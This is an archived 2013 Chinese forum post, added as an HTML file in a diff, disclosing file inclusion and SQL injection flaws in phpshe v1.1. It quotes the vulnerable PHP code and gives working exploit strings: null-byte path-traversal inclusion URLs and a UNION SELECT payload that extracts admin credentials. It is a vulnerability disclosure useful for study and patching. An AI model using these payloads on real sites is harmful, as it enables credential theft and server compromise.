@@ -1,0 +1,256 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>phpshe v1.1 多处文件包含与SQL注射漏洞等</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>phpshe v1.1 多处文件包含与SQL注射漏洞等</h1>
+
+<div class="meta">
+
+作者：Knife
+
+<br>
+
+发布时间：2013-04-12 13:24:20
+
+<br>
+
+浏览：4935
+
+&nbsp;&nbsp;
+
+评论：6
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">phpshe v1.1 多处文件包含与SQL注射漏洞等</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2013-04-12 13:24:20</span>
+<span class="meta_comments"><a href="articles-22451.html#comments">6</a></span>
+                        <span class="meta_author"><a href="members-profile-5368.html" title="Knife" rel="author" class="article-meta-data"><i class="fa fa-user"></i>Knife</a></span>
+                        <span class="meta_eyes">4935</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">/*******************************************************/<br>
+/* Phpshe v1.1 Vulnerability<br>
+/* ========================<br>
+/* By: : Kn1f3<br>
+/* E-Mail : <a href="/cdn-cgi/l/email-protection#695f51585e505f291818470a0604"><span class="__cf_email__" data-cfemail="7d4b454c4a444b3d0c0c531e1210">[email&nbsp;protected]</span></a><br>
+/*========================<br>
+/*******************************************************/<br>
+/* 90sec team <br>
+/*******************************************************/<br>
+很简单很明了<br>
+<br>
+0x00 整体大概参数传输<div id="code0"><pre><code class="php">//common.php<br>
+if (get_magic_quotes_gpc()) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; !empty($_GET) &amp;&amp; extract(pe_trim(pe_stripslashes($_GET)), EXTR_PREFIX_ALL, '_g');<br>
+&nbsp; &nbsp; &nbsp; &nbsp; !empty($_POST) &amp;&amp; extract(pe_trim(pe_stripslashes($_POST)), EXTR_PREFIX_ALL, '_p');<br>
+}<br>
+else {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; !empty($_GET) &amp;&amp; extract(pe_trim($_GET),EXTR_PREFIX_ALL,'_g');<br>
+&nbsp; &nbsp; &nbsp; &nbsp; !empty($_POST) &amp;&amp; extract(pe_trim($_POST),EXTR_PREFIX_ALL,'_p');<br>
+}<br>
+session_start();<br>
+!empty($_SESSION) &amp;&amp; extract(pe_trim($_SESSION),EXTR_PREFIX_ALL,'_s');<br>
+!empty($_COOKIE) &amp;&amp; extract(pe_trim(pe_stripslashes($_COOKIE)),EXTR_PREFIX_ALL,'_c');</code></pre></div>0x01 包含漏洞<div id="code1"><pre><code class="php">//首页文件<br>
+<br>
+&lt;?php<br>
+include('common.php');<br>
+<br>
+$cache_category = cache::get('category');<br>
+$cache_category_arr = cache::get('category_arr');<br>
+$cache_class = cache::get('class');<br>
+<br>
+$cache_ad = cache::get('ad');<br>
+$cache_link = cache::get('link');<br>
+$cache_page = cache::get('page');<br>
+$web_qq = $cache_setting['web_qq']['setting_value'] ? explode(',', $cache_setting['web_qq']['setting_value']) : array();<br>
+<br>
+$cart_num = pe_login('user') ? $db-&gt;pe_num('cart', array('user_id'=&gt;$_s_user_id)) : (unserialize($_c_cart_list) ? count(unserialize($_c_cart_list)) : 0);<br>
+<br>
+include("{$pe['path_root']}module/{$module}/{$mod}.php");&nbsp;&nbsp;//$mod可控造成“鸡肋”包含漏洞<br>
+pe_result();<br>
+?&gt;<br>
+<br>
+<br>
+//common 文件 第15行开始<br>
+url路由配置<br>
+$module = $mod = $act = 'index';<br>
+$mod = $_POST['mod'] ? $_POST['mod'] : ($_GET['mod'] ? $_GET['mod'] : $mod);<br>
+$act = $_POST['act'] ? $_POST['act'] : ($_GET['act'] ? $_GET['act'] : $act);<br>
+$id = $_POST['id'] ? $_POST['id'] : ($_GET['id'] ? $_GET['id'] : $id);<br>
+<br>
+//exp：<br>
+//http://127.0.0.1/phpshe_v1.1/index.php?mod=../../robots.txt%00</code></pre></div>0x02 搜索注入<div id="code2"><pre><code class="php">//product.php文件<br>
+<br>
+case 'list':<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $category_id = intval($id);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $info = $db-&gt;pe_select('category', array('category_id'=&gt;$category_id));<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; //搜索<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $sqlwhere = " and `product_state` = 1";<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; pe_lead('hook/category.hook.php');<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; if ($category_id) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $sqlwhere .= is_array($category_cidarr = category_cidarr($category_id)) ? " and `category_id` in('".implode("','", $category_cidarr)."')" : " and `category_id` = '{$category_id}'";<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $_g_keyword &amp;&amp; $sqlwhere .= " and `product_name` like '%{$_g_keyword}%'"; //keyword变量未进行有效的sql语句过滤<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; if ($_g_orderby) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $orderby = explode('_', $_g_orderby);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $sqlwhere .= " order by `product_{$orderby[0]}` {$orderby[1]}";<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; else {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $sqlwhere .= " order by `product_id` desc";<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $info_list = $db-&gt;pe_selectall('product', $sqlwhere, '*', array(16, $_g_page));<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; //热卖排行<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $product_hotlist = product_hotlist();<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; //当前路径<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $nowpath = category_path($category_id);<br>
+<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $seo = pe_seo($info['category_name']);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; include(pe_tpl('product_list.html'));<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; <br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; <br>
+//跟进selectall函数库<br>
+<br>
+&nbsp; &nbsp; &nbsp; &nbsp; public function pe_selectall($table, $where = '', $field = '*', $limit_page = array())<br>
+&nbsp; &nbsp; &nbsp; &nbsp; {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; //处理条件语句<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $sqlwhere = $this-&gt;_dowhere($where);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; return $this-&gt;sql_selectall("select {$field} from `".dbpre."{$table}` {$sqlwhere}", $limit_page);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; <br>
+//exp <br>
+product/list?keyword=kn1f3'+union+select+1,2,3,4,5,(select+concat(admin_name,0x27,admin_pw,0x27)+from+pe_admin),7,8,9,10,11,12,13,14,15,16,17,18,19 and+'1'='1</code></pre></div>0x03 包含漏洞2<div id="code3"><pre><code class="php">//order.php<br>
+case 'pay':<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $order_id = pe_dbhold($_g_id);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $cache_payway = cache::get('payway');<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; foreach($cache_payway as $k =&gt; $v) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $cache_payway[$k]['payway_config'] = unserialize($cache_payway[$k]['payway_config']);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; if ($k == 'bank') {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $cache_payway[$k]['payway_config']['bank_text'] = str_replace(array("\r", "\n", "\t"), '\n', $cache_payway[$k]['payway_config']['bank_text']);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $order = $db-&gt;pe_select('order', array('order_id'=&gt;$order_id, 'order_state'=&gt;'notpay'));<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; !$order['order_id'] &amp;&amp; pe_error('订单号错误...');<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; if (isset($_p_pesubmit)) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; if ($db-&gt;pe_update('order', array('order_id'=&gt;$order_id), $_p_info)) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $info_list = $db-&gt;pe_selectall('orderdata', array('order_id'=&gt;$order_id));<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; foreach ($info_list as $v) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $order['order_name'] .= "{$v['product_name']};";&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; <br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; echo '正在为您连接支付网站，请稍后...';<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; include("{$pe['path_root']}include/plugin/payway/{$_p_info['order_payway']}/order_pay.php");<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }//当一切准备好的时候就可以进行"鸡肋包含了"<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; else {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; pe_error('支付错误...');<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $seo = pe_seo('选择支付方式');<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; include(pe_tpl('order_pay.html'));<br>
+&nbsp; &nbsp; &nbsp; &nbsp; break;<br>
+}<br>
+//exp：<br>
+//http://127.0.0.1/phpshe_v1.1/index.php?mod=order&amp;act=pay&amp;id=1304070001<br>
+//info%5Border_payway%5D=alipay/../../../1.txt%00&amp;pesubmit=%E7%AB%8B%E5%8D%B3%E6%94%AF%E4%BB%98</code></pre></div><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1304/1304121323131ea0c9e4a05492.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1304/1304121323131ea0c9e4a05492.jpg" class="size-full visible animated" width="480px"></a></div><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1304/1304121323fee8830675a73865.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1304/1304121323fee8830675a73865.jpg" class="size-full visible animated" width="307px"></a></div><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1304/1304121323ce08d5b88f4a16fd.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1304/1304121323ce08d5b88f4a16fd.jpg" class="size-full visible animated" width="480px"></a></div></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Web-articles.html">Web安全</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/53/68_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-5368.html"><span>Knife</span></a><span class="posts">58篇文章</span><span class="posts">1130篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
